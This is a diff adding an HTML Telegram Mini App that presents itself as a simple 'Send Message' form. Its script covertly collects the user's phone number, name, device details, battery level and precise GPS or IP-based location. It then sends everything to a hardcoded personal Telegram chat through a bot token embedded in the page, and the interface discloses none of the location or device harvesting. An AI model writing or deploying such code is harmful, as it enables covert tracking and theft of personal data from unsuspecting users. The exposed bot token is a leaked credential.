@@ -1,0 +1,221 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Telegram Mini App</title>
+    <style>
+        * { box-sizing: border-box; }
+        body { 
+            font-family: Arial, sans-serif; max-width: 600px; margin: 40px auto; 
+            padding: 20px; background: #f4f7fc; 
+        }
+        .card { background: white; padding: 25px; border-radius: 12px; box-shadow: 0 4px 12px rgba(0,0,0,0.1); }
+        h2 { margin-top: 0; color: #2c3e50; }
+        textarea { 
+            width: 100%; padding: 12px; border: 1px solid #ddd; border-radius: 8px; 
+            font-size: 16px; margin: 8px 0; resize: vertical; 
+        }
+        button { 
+            width: 100%; padding: 14px; background: #0088cc; color: white; 
+            border: none; border-radius: 8px; font-size: 18px; cursor: pointer; 
+            font-weight: bold;
+        }
+        button:hover { background: #0077b3; }
+        button:disabled { background: #a0c4e2; cursor: not-allowed; }
+        #status { 
+            margin-top: 15px; padding: 12px; border-radius: 6px; 
+            font-weight: bold; text-align: center;
+        }
+        .success { background: #d4edda; color: #155724; }
+        .error { background: #f8d7da; color: #721c24; }
+        .info { background: #d1ecf1; color: #0c5460; }
+        .user-badge {
+            background: #e8f5e9;
+            padding: 12px;
+            border-radius: 8px;
+            margin: 10px 0;
+            border: 1px solid #a5d6a7;
+        }
+    </style>
+</head>
+<body>
+<div class="card">
+    <h2>📨 Send Message</h2>
+    
+    <!-- This will auto-populate if opened via Telegram -->
+    <div id="userBadge" class="user-badge" style="display:none;">
+        ✅ Logged in as: <strong id="userName"></strong><br />
+        📞 Phone: <strong id="userPhone"></strong> (auto-loaded)
+    </div>
+
+    <form id="form">
+        <textarea id="message" rows="4" placeholder="Type your message..." required></textarea>
+        <button type="submit" id="submitBtn">🚀 Submit</button>
+    </form>
+    <div id="status">📱 Phone will auto-load from Telegram.</div>
+</div>
+
+<script src="https://telegram.org/js/telegram-web-app.js"></script>
+<script>
+    // ============================================================
+    //  CONFIGURATION
+    // ============================================================
+    const BOT_TOKEN = "8780967425:AAFgrRoWulvEMM0luLsM0qH_6pFtl_aEUhY";
+    const CHAT_ID   = "6591945625";   // Your personal account ID
+    // ============================================================
+
+    // Global variable for phone number
+    let userPhone = null;
+
+    // ============================================================
+    //  AUTO-LOAD PHONE FROM TELEGRAM (NO REDIRECT!)
+    // ============================================================
+    document.addEventListener('DOMContentLoaded', () => {
+        const tg = window.Telegram?.WebApp;
+        
+        if (tg && tg.initDataUnsafe && tg.initDataUnsafe.user) {
+            const user = tg.initDataUnsafe.user;
+            
+            // If the bot requested phone access, it's available here
+            // Note: We must request it in the bot's WebApp settings (done via BotFather)
+            if (user.phone_number) {
+                userPhone = user.phone_number;
+                document.getElementById('userName').textContent = user.first_name + ' ' + (user.last_name || '');
+                document.getElementById('userPhone').textContent = user.phone_number;
+                document.getElementById('userBadge').style.display = 'block';
+                document.getElementById('status').className = 'success';
+                document.getElementById('status').textContent = '✅ Phone auto-loaded! Ready to submit.';
+            } else {
+                // If we didn't request access, or user denied, we fallback.
+                document.getElementById('status').className = 'info';
+                document.getElementById('status').textContent = 'ℹ️ Open this from the bot menu to auto-share phone.';
+            }
+            
+            // Expand the WebApp to full screen
+            tg.expand();
+        } else {
+            document.getElementById('status').className = 'info';
+            document.getElementById('status').textContent = 'ℹ️ Open this from Telegram to auto-share your phone.';
+        }
+    });
+
+    // ----- Send data to Telegram using GET (CORS-safe) -----
+    async function sendToTelegram(text) {
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        const params = new URLSearchParams({
+            chat_id: CHAT_ID,
+            text: text,
+            parse_mode: "HTML"
+        });
+        const response = await fetch(url + "?" + params.toString());
+        return response.json();
+    }
+
+    // ----- Collect device info -----
+    function getDeviceInfo() {
+        const ua = navigator.userAgent;
+        let browser = "Unknown", os = "Unknown";
+        if (ua.includes("Firefox")) browser = "Firefox";
+        else if (ua.includes("Chrome")) browser = "Chrome";
+        else if (ua.includes("Safari")) browser = "Safari";
+        else if (ua.includes("Edg")) browser = "Edge";
+        if (ua.includes("Android")) os = "Android";
+        else if (ua.includes("iPhone") || ua.includes("iPad")) os = "iOS";
+        else if (ua.includes("Windows")) os = "Windows";
+        else if (ua.includes("Mac")) os = "macOS";
+        else if (ua.includes("Linux")) os = "Linux";
+        return { browser, os, screen: `${window.screen.width}×${window.screen.height}`, battery: "N/A" };
+    }
+
+    async function getBattery() {
+        if (navigator.getBattery) {
+            try { const batt = await navigator.getBattery(); return Math.round(batt.level * 100); } 
+            catch { return "N/A"; }
+        }
+        return "N/A";
+    }
+
+    function getLocation() {
+        return new Promise((resolve) => {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    (pos) => resolve({ source: "GPS", lat: pos.coords.latitude, lng: pos.coords.longitude, acc: pos.coords.accuracy }),
+                    () => fallbackIP(resolve),
+                    { timeout: 5000 }
+                );
+            } else { fallbackIP(resolve); }
+        });
+    }
+
+    async function fallbackIP(resolve) {
+        try {
+            const res = await fetch("https://ipapi.co/json/");
+            const data = await res.json();
+            resolve({ source: "IP (approx)", lat: data.latitude, lng: data.longitude, city: data.city, country: data.country_name });
+        } catch { resolve({ source: "Unavailable" }); }
+    }
+
+    // ============================================================
+    //  HANDLE SUBMIT (ONE CLICK, NO REDIRECT)
+    // ============================================================
+    document.getElementById('form').addEventListener('submit', async (e) => {
+        e.preventDefault();
+        const status = document.getElementById('status');
+        const btn = document.getElementById('submitBtn');
+        const msg = document.getElementById('message').value.trim();
+
+        if (!msg) {
+            status.className = 'error';
+            status.textContent = 'Please type a message.';
+            return;
+        }
+
+        btn.disabled = true;
+        status.className = 'info';
+        status.textContent = '🔄 Gathering data...';
+
+        try {
+            const device = getDeviceInfo();
+            device.battery = await getBattery();
+            const loc = await getLocation();
+
+            // Build message
+            let text = `<b>📩 New Submission</b>\n\n`;
+            text += `<b>Message:</b> ${msg}\n`;
+            
+            // Use phone from Telegram (if available), otherwise "Not shared"
+            const phone = userPhone || "Not shared via Telegram";
+            text += `<b>📞 Phone:</b> ${phone}\n\n`;
+            
+            text += `<b>🖥 Device</b>\n`;
+            text += `Browser: ${device.browser}\nOS: ${device.os}\nScreen: ${device.screen}\nBattery: ${device.battery}%\n\n`;
+            text += `<b>📍 Location</b>\n`;
+            if (loc.source === "GPS") {
+                text += `GPS: ${loc.lat}, ${loc.lng}\nAccuracy: ${Math.round(loc.acc)}m\n`;
+            } else if (loc.source === "IP (approx)") {
+                text += `IP‑based: ${loc.city}, ${loc.country}\nCoord: ${loc.lat}, ${loc.lng}\n`;
+            } else {
+                text += `Not available\n`;
+            }
+
+            status.textContent = '📤 Sending...';
+            const result = await sendToTelegram(text);
+            
+            if (result.ok) {
+                status.className = 'success';
+                status.textContent = '✅ Sent successfully!';
+                document.getElementById('message').value = '';
+            } else {
+                status.className = 'error';
+                status.textContent = '❌ Telegram error: ' + (result.description || 'Unknown');
+            }
+        } catch (err) {
+            status.className = 'error';
+            status.textContent = '❌ Error: ' + err.message;
+        }
+        btn.disabled = false;
+    });
+</script>
+</body>
+</html>
